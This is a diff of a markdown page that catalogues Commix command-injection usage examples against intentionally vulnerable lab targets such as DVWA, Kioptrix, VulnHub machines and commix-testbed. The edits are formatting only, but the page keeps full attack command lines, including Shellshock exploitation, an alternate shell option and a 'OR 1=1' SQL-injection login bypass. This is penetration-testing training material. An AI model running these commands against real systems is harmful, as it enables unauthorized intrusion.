@@ -15,7 +15,7 @@ This document presents a curated collection of Commix usage examples targeting v
 - The vulnerable target endpoint or parameter.
 - The exact command used to exploit the vulnerability.
 
-### 1. [Damn Vulnerable Web Application](http://www.dvwa.co.uk/)
+#### 1. [Damn Vulnerable Web Application](http://www.dvwa.co.uk/)
 
 **Description:**  
 Command injection vulnerability in `vulnerabilities/exec/`. DVWA offers multiple security levels, and each alters input sanitization behavior. 
@@ -51,8 +51,6 @@ python commix.py --url="http://192.168.178.58/DVWA-1.0.8/vulnerabilities/exec/#"
 --web-root="/var/www/html/"
 ```
 
-***
-
 #### 2. [php-Charts 1.0](http://www.exploit-db.com/exploits/25496/)
 
 **Description:**  
@@ -65,8 +63,6 @@ python commix.py --url="http://192.168.178.55/php-charts_v1.0/wizard/index.php?t
 --suffix="//"
 ```
 
-***
-   
 #### 3. [OWASP Mutillidae](https://www.owasp.org/index.php/Category:OWASP_Mutillidae)
 
 **Description:**  
@@ -80,8 +76,6 @@ python commix.py --url="http://192.168.178.46/mutillidae/index.php?popUpNotifica
 --proxy="127.0.0.1:8081"
 ```
 
-***
-
 #### 4. [Persistence](https://www.vulnhub.com/entry/persistence-1,103/)
 
 **Description:**  
@@ -93,7 +87,6 @@ python commix.py --url="http://192.168.178.8/debug.php" \
 --data="addr=127.0.0.1" \
 --alter-shell="Python"
 ```
-***
 
 #### 5. [Damn Vulnerable NodeJS Application](https://github.com/appsecco/dvna)
 
@@ -106,7 +99,6 @@ python commix.py --url="http://127.0.0.1:9090/app/ping" \
 --data "address=127.0.0.1" \
 --cookie="connect.sid=s%3AIdvte5ieuGQC5C8jt5aSyUTSF8xZtls8.3fwCVsyypx%2BLGXtiF1JTBrqbmjp%2B29vwKoL0uxcHub8"
 ```
-***
 
 #### 6. [Kioptrix: Level 1.1 (#2)](http://www.kioptrix.com/dlvm/Kioptrix_Level_2.rar)
 
@@ -120,7 +112,6 @@ python commix.py --url="http://192.168.178.2/pingit.php" \
 --auth-url="http://192.168.178.2/index.php" \
 --auth-data="uname=admin&psw=%27+OR+1%3D1--+-&btnLogin=Login"
 ```
-***
 
 #### 7. [Kioptrix: 2014 (#5)](https://www.vulnhub.com/entry/kioptrix-2014-5,62/)
 
@@ -134,7 +125,6 @@ python commix.py --url="http://192.168.178.6:8080/phptax/drawimage.php?pfilez=12
 --technique="f" \
 --web-root="/"
 ```
-***
 
 #### 8. [CVE-2014-6271/Shellshock](https://pentesterlab.com/exercises/cve-2014-6271):
 
@@ -147,7 +137,6 @@ Commix can exploit Bash environment variable injection flaws directly with `--sh
 ```bash  
 python commix.py --url="http://192.168.178.4/cgi-bin/status/" --shellshock
 ```
-***
 
 #### 9. [commix-testbed (cookie)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/cookie/cookie(classic).php)
 
@@ -162,7 +151,6 @@ python commix.py --url="http://127.0.0.1/scenarios/cookie/cookie(classic).php" \
 --level=2 \
 --cookie="addr=127.0.0.1"
 ```
-***
 
 #### 10. Example against [commix-testbed (user-agent)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/user-agent/ua(classic).php)
 
@@ -175,7 +163,6 @@ python commix.py --url="http://127.0.0.1/scenarios/user-agent/ua(blind).php" \
 --level=3 \
 -p user-agent
 ```
-***
 
 #### 11. [commix-testbed (referer)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/referer/referer(classic).php)
 
@@ -188,7 +175,6 @@ python commix.py --url="http://127.0.0.1/scenarios/referer/referer(classic).php"
 --level=3 \
 -p referer
 ```
-***
 
 #### 12. [Flick 2](https://www.vulnhub.com/entry/flick-2,122/)
 
@@ -201,7 +187,6 @@ python commix.py --url="https://192.168.2.12/do/cmd/*" \
 --headers="X-UUID:commix\nX-Token:dTGzPdMJlOoR3CqZJy7oX9JU72pvwNEF" \
 --base64
 ```
-***
 
 #### 13. [commix-testbed (JSON-based)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/regular/POST/classic_json.php):
 
@@ -213,7 +198,6 @@ Classic injection in JSON body, `addr` field. Commix detects JSON content automa
 python commix.py --url="http://127.0.0.1/scenarios/regular/POST/classic_json.php" \
 --data='{"addr":"127.0.0.1","name":"ancst"}'
 ```
-***
 
 #### 14. [SickOs 1.1](https://www.vulnhub.com/entry/sickos-11,132/)
 
@@ -226,9 +210,8 @@ python commix.py --url="http://192.168.2.8/cgi-bin/status" \
 --shellshock \
 --proxy="192.168.2.8:3128"
 ```
-***
 
-#### [Damn Vulnerable GraphQL Application](https://github.com/dolevf/Damn-Vulnerable-GraphQL-Application)
+#### 15. [Damn Vulnerable GraphQL Application](https://github.com/dolevf/Damn-Vulnerable-GraphQL-Application)
 
 **Description:**  
 GraphQL mutation and query-based command injection.
@@ -249,7 +232,6 @@ python commix.py --url="http://127.0.0.1:5000/graphql" \
 --data='{"query":"query {systemDiagnostics(username:\"admin\" , password:\"admin123\" , cmd:\"test\")}"}' \
 -p cmd
 ```
-***
 
 #### 16. [commix-testbed (XML-based)](https://github.com/commixproject/commix-testbed/blob/master/scenarios/regular/POST/classic_xml.php)
 
@@ -261,7 +243,6 @@ XML payload in body, `addr` element vulnerable.
 python commix.py --url="http://127.0.0.1/scenarios/regular/POST/classic_xml.php" \
 --data='<?xml version="1.0" encoding="UTF-8"?><ping><addr>127.0.0.1</addr><count>4</count></ping>'
 ```
-***
 
 #### 17. [Damn Vulnerable Web Sockets](https://github.com/interference-security/DVWS)
 
